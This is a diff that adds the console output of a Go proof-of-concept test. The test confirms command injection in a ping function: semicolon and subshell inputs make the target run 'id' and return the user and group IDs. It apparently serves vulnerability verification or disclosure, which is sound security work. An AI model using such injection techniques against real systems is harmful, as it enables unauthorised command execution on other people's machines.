@@ -1,0 +1,6 @@
+$ go test -v ./poc/
+=== RUN   TestCommandInjectionPing
+    cmdi_test.go:45: command injection confirmed: baseline="127.0.0.1\n" semicolon="127.0.0.1\nuid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\n" subshell="uid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\n"
+--- PASS: TestCommandInjectionPing (0.01s)
+PASS
+ok  	pocverify/poc	0.014s
